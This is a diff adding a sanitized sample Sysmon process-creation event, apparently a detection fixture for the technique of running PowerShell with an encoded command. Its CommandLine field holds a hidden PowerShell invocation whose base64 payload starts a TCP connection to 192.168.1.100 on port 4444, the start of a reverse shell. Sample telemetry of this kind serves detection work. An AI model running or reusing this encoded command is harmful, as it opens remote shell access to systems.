@@ -1,0 +1,46 @@
+<!-- Sample Sysmon EventID 1 - Process Creation -->
+<!-- Technique: T1059.001 - PowerShell Encoded Command -->
+<!-- Sanitized: real hostnames/IPs/usernames replaced with placeholders -->
+<Event xmlns='http://schemas.microsoft.com/win/2004/08/events/event'>
+  <System>
+    <Provider Name='Microsoft-Windows-Sysmon' Guid='{5770385f-c22a-43e0-bf4c-06f5698ffbd9}'/>
+    <EventID>1</EventID>
+    <Version>5</Version>
+    <Level>4</Level>
+    <Task>1</Task>
+    <Opcode>0</Opcode>
+    <Keywords>0x8000000000000000</Keywords>
+    <TimeCreated SystemTime='2024-01-15T14:23:11.456Z'/>
+    <EventRecordID>48922</EventRecordID>
+    <Correlation/>
+    <Execution ProcessID='4' ThreadID='124'/>
+    <Channel>Microsoft-Windows-Sysmon/Operational</Channel>
+    <Computer>WORKSTATION-01.corp.local</Computer>
+    <Security UserID='S-1-5-18'/>
+  </System>
+  <EventData>
+    <Data Name='RuleName'>-</Data>
+    <Data Name='UtcTime'>2024-01-15 14:23:11.456</Data>
+    <Data Name='ProcessGuid'>{A1B2C3D4-1234-5678-ABCD-EF0123456789}</Data>
+    <Data Name='ProcessId'>4892</Data>
+    <Data Name='Image'>C:\Windows\System32\WindowsPowerShell\v1.0\powershell.exe</Data>
+    <Data Name='FileVersion'>10.0.19041.1</Data>
+    <Data Name='Description'>Windows PowerShell</Data>
+    <Data Name='Product'>Microsoft® Windows® Operating System</Data>
+    <Data Name='Company'>Microsoft Corporation</Data>
+    <Data Name='OriginalFileName'>PowerShell.EXE</Data>
+    <Data Name='CommandLine'>powershell.exe -NonI -W Hidden -EncodedCommand JABjAGwAaQBlAG4AdAAgAD0AIABOAGUAdwAtAE8AYgBqAGUAYwB0ACAAUwB5AHMAdABlAG0ALgBOAGUAdAAuAFMAbwBjAGsAZQB0AHMALgBUAEMAUABDAGwAaQBlAG4AdAAoACIAMQA5ADIALgAxADYAOAAuADEALgAxADAAMAAiACwANAA0ADQANAA=</Data>
+    <Data Name='CurrentDirectory'>C:\Windows\system32\</Data>
+    <Data Name='User'>CORP\john.doe</Data>
+    <Data Name='LogonGuid'>{B2C3D4E5-2345-6789-BCDE-F01234567890}</Data>
+    <Data Name='LogonId'>0x7f3a9</Data>
+    <Data Name='TerminalSessionId'>1</Data>
+    <Data Name='IntegrityLevel'>High</Data>
+    <Data Name='Hashes'>MD5=7353F60B1739074EB17C5F4DDDEFE239,SHA256=A8E2F3B1C9D04E5F6A7B8C9D0E1F2A3B4C5D6E7F8A9B0C1D2E3F4A5B6C7D8E9</Data>
+    <Data Name='ParentProcessGuid'>{C3D4E5F6-3456-789A-CDEF-012345678901}</Data>
+    <Data Name='ParentProcessId'>3456</Data>
+    <Data Name='ParentImage'>C:\Windows\System32\cmd.exe</Data>
+    <Data Name='ParentCommandLine'>cmd.exe /c malicious.bat</Data>
+    <Data Name='ParentUser'>CORP\john.doe</Data>
+  </EventData>
+</Event>
